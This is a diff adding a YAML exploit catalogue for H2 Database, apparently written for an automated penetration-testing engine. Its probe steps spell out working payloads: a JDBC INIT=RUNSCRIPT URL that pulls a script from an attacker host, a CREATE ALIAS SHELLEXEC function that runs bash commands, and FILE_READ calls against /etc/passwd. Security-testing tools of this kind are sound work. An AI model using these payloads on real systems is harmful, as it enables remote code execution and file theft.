@@ -1,0 +1,224 @@
+# H2 Database — 利用面集合
+#
+# 覆盖 H2 三类互相独立的攻击面：
+#   1. jdbc_url_init_runscript  JDBC 连接串控制 → 远程加载脚本 → RCE
+#   2. sql_alias_exec           SQL 执行权 → CREATE ALIAS → RCE
+#   3. sql_file_access          SQL 执行权 → FILE_READ/FILE_WRITE → 文件读写
+#
+# 三条 entry 共享同一批前置能力，因此一次指纹确认可同时激活多条候选，
+# 也可能互相解锁（entry 2 成功后授予 exec.cmd，反过来满足 entry 1 的
+# any_of 分支）。
+#
+# ---------------------------------------------------------------------
+# 两条版本线，务必分清（本文件的写法依赖这个区分）：
+#
+#   A. surface 区间（entry.requires.version.ranges）
+#      = 这个「利用面」在哪些版本存在。
+#      例：INIT=RUNSCRIPT 是 H2 的连接串特性，1.4.197 之后一直存在，
+#      即使官方后续补了 CVE-2022-23221，特性本身仍在。
+#
+#   B. CVE 区间（vulns/*.jsonl 里每条记录自己的 affected_versions）
+#      = 某个 CVE 编号在哪些版本被认定受影响。
+#      例：CVE-2022-23221 只覆盖 "<2.0.206" 与 ">=2.1.0 <2.1.210"。
+#
+# 候选排队看 A（利用面存不存在）；报告里写不写某个 CVE 号看 B。
+# A 成立但 B 不成立 → 这是「产品特性被误用」型发现，不挂 CVE 号，
+# 但仍然要测、仍然要报（厂商立场：H2 不应部署在不受信网络中）。
+# =====================================================================
+
+product: h2
+product_aliases: [h2database, h2 database, h2db]
+
+entries:
+
+  # ------------------------------------------------------------------
+  - entry: jdbc_url_init_runscript
+    name: H2 INIT=RUNSCRIPT 远程加载脚本执行命令
+    surface: rce
+    cves: [CVE-2022-23221]
+    severity_hint: critical
+
+    # 需要能控制 JDBC 连接串（连接串由攻击者可控的输入拼装），
+    # 且目标能出网去取脚本。或已具备 exec.cmd 则无需出网。
+    requires:
+      all_of: []
+      any_of:
+        - [{cap: input.jdbc_url, scope: asset}]
+        - [{cap: exec.cmd, scope: host}]
+      none_of: []
+      # 版本条件：INIT=RUNSCRIPT 这个特性存在的版本范围。
+      # 不写 info.version 前置——版本未知时条件求值为 UNKNOWN，
+      # 引擎会自动把缺口记成 info.version@asset。
+      version:
+        product: h2
+        ranges: [">=1.4.197"]
+    unknown_version_policy: probe
+
+    detect:
+      - "HTTP 响应头 Server: H2 或 X-h2"
+      - "端口 9092 上能完成 JDBC 握手"
+      - "报错栈含 org.h2.jdbc.JdbcConnection"
+      - "路径 /h2-console 可访问"
+
+    probe:
+      - id: s1
+        title: 确认版本与 JDBC 服务形态
+        action: "在目标上探测 H2 版本（SELECT H2VERSION() 或报错信息 / 9092 端口 / banner），并确认该 H2 实例是否有对外的 JDBC 端口"
+        expect: "拿到版本号字符串，或确认 9092 端口开放且握手成功"
+      - id: s2
+        title: 构造带 INIT 的连接串
+        action: "构造 jdbc:h2:mem:test;INIT=RUNSCRIPT FROM 'http://<attacker_host>:<port>/p.sql'，通过存在注入点的位置传入（参数/头/配置），观察目标是否发起该 HTTP 请求"
+        expect: "我方监听器收到来自目标主机的 GET /p.sql 请求"
+      - id: s3
+        title: 脚本内容回显验证
+        action: "把 p.sql 内容换成写入唯一标记并回显的形式（如 CALL SLEEP(1) 或写表后 SELECT），再次触发"
+        expect: "响应中出现本次唯一标记，或观察到明显的执行延迟"
+      - id: s4
+        title: 隔离确认
+        action: "用一个随机不存在的脚本路径重跑一次，确认无请求"
+        expect: "无请求（排除我方网络/代理造成的假阳性）"
+
+    success_criteria:
+      - "我方收到目标主动发起的脚本请求，且 URL 与本次唯一标记一致"
+      - "重复测试可稳定复现，且隔离路径不产生请求"
+
+    grants:
+      - cap: exec.cmd
+        scope: host
+      - cap: net.outbound_http
+        scope: asset
+
+    evidence_template: |
+      JDBC 连接串: jdbc:h2:mem:test;INIT=RUNSCRIPT FROM 'http://<attacker_host>:<port>/p.sql'
+      脚本标记: <UNIQUE_MARKER>
+      回连证据: 我方 <attacker_host>:<port> 收到来自 <target_ip> 的 GET /p.sql
+      H2 版本: <version_or_unknown>
+      CVE 归因: <版本命中 CVE-2022-23221 则写该编号，否则写「产品特性被误用，无对应 CVE」>
+
+    references:
+      - https://www.h2database.com/html/features.html
+      - https://hacktricks.wiki/en/network-services-pentesting/pentesting-web/h2-java-sql-database.html
+      - https://nvd.nist.gov/vuln/detail/CVE-2022-23221
+
+  # ------------------------------------------------------------------
+  - entry: sql_alias_exec
+    name: H2 CREATE ALIAS 执行系统命令
+    surface: rce
+    # CVE-2018-10054 是 NVD 收录的「CREATE ALIAS 可执行任意 Java 代码」。
+    # 厂商立场是「这不是漏洞，是部署不当」，所以官方从未「修复」，
+    # CVE 区间很窄（只标了 1.4.197），但利用面在所有现代版本都存在。
+    cves: [CVE-2018-10054]
+    severity_hint: critical
+
+    # 只要有 SQL 执行权即可。CREATE ALIAS AS 需要 JDK 带 javac；
+    # CREATE ALIAS FOR（反射静态方法）只需 JRE，因此 requirements 里
+    # 不设 javac 前置——探测阶段会自然失败并转向 FOR 形式。
+    requires:
+      all_of:
+        - cap: db.query_read
+          scope: asset
+      any_of: []
+      none_of: []
+      version:
+        product: h2
+        ranges: [">=1.4.197"]
+    unknown_version_policy: probe
+
+    detect:
+      - "存在 SQL 执行入口（应用自身的查询功能、报错注入点、H2 Console）"
+      - "SQL 语法被数据库接受（SELECT 1 成功）"
+
+    probe:
+      - id: s1
+        title: 确认 SQL 执行通道
+        action: "执行 SELECT 1 确认通道可用，并读取 H2VERSION() 拿到版本"
+        expect: "返回结果集，含版本字符串"
+      - id: s2
+        title: CREATE ALIAS AS（需要 javac）
+        action: "CREATE ALIAS SHELLEXEC AS $$ String shellexec(String cmd) throws java.io.IOException { String[] c = {\"bash\", \"-c\", cmd}; java.util.Scanner s = new java.util.Scanner(Runtime.getRuntime().exec(c).getInputStream()).useDelimiter(\"\\A\"); return s.hasNext() ? s.next() : \"\"; } $$; 然后 CALL SHELLEXEC('id')"
+        expect: "返回 id 命令输出（uid=...）；若报 'Cannot run program javac' 则说明是 JRE，转 s3"
+      - id: s3
+        title: CREATE ALIAS FOR 反射（JRE 路径）
+        action: "若 s2 因缺 javac 失败，改用反射形式：CREATE ALIAS NEW_INSTANCE FOR 'org.springframework.cglib.core.ReflectUtils.newInstance(java.lang.String,java.lang.Class[],java.lang.Object[])'; CREATE ALIAS CLASS_FOR_NAME FOR 'java.lang.Class.forName(java.lang.String)'; 配合远端 XML bean（java.lang.ProcessBuilder）落地执行"
+        expect: "命令输出回显"
+      - id: s4
+        title: 区分数据库报错与沙箱拒绝
+        action: "用一个必然失败的命令（如 'nonexistent_binary_xyz'）重跑"
+        expect: "报错信息表明是目标侧执行环境返回，而非我方请求被拦"
+
+    success_criteria:
+      - "命令输出真实回显到会话（如 id / whoami / hostname 的内容）"
+
+    grants:
+      - cap: exec.cmd
+        scope: host
+
+    evidence_template: |
+      SQL 语句: <CREATE ALIAS 语句原文>
+      调用: CALL SHELLEXEC('id')
+      输出: <id 输出原文>
+      H2 版本: <version_or_unknown>
+      JDK 环境: <含 javac / 纯 JRE>
+      CVE 归因: <版本命中 CVE-2018-10054 则写该编号，否则写「产品特性被误用，无对应 CVE」>
+
+    references:
+      - https://www.h2database.com/html/commands.html
+      - https://exp10it.io/posts/h2-rce-in-jre-17/
+      - https://nvd.nist.gov/vuln/detail/CVE-2018-10054
+
+  # ------------------------------------------------------------------
+  - entry: sql_file_access
+    name: H2 SQL 文件读写
+    surface: file_read
+    # FILE_READ / FILE_WRITE 是 H2 的内置文件函数，不是漏洞编号。
+    # 厂商立场同前：不应把 H2 暴露在不受信网络。
+    cves: []
+    severity_hint: high
+
+    requires:
+      all_of:
+        - cap: db.query_read
+          scope: asset
+      any_of: []
+      none_of: []
+      version:
+        product: h2
+        ranges: [">=1.4.197"]
+    unknown_version_policy: probe
+
+    detect:
+      - "存在 SQL 执行入口"
+
+    probe:
+      - id: s1
+        title: 读取本地文件
+        action: "SELECT FILE_READ('/etc/passwd'); 若被禁用则试 CSVREAD('file:/etc/passwd') 或 CALL FILE_READ('/etc/passwd')"
+        expect: "返回文件内容"
+      - id: s2
+        title: 写文件验证
+        action: "SELECT FILE_WRITE('/tmp/<unique_marker>.txt', 'marker') 然后读回"
+        expect: "写入并读回成功"
+      - id: s3
+        title: 判断目标主机
+        action: "读 /etc/hostname 或执行 SELECT FILE_READ('/proc/self/cgroup') 判断容器/主机环境"
+        expect: "拿到主机名或 cgroup 信息"
+
+    success_criteria:
+      - "读出的内容与目标主机上该路径的实际内容一致（非空且格式合理）"
+      - "写文件路径可读回本次标记"
+
+    grants:
+      - cap: file.read
+        scope: host
+      - cap: file.write
+        scope: host
+
+    evidence_template: |
+      SQL: <FILE_READ 语句原文>
+      读取路径: /etc/passwd
+      内容片段: <前几行>
+      写入验证: /tmp/<marker>.txt 读回 <marker>
+
+    references:
+      - https://www.h2database.com/html/commands.html
+      - https://hacktricks.wiki/en/network-services-pentesting/pentesting-web/h2-java-sql-database.html
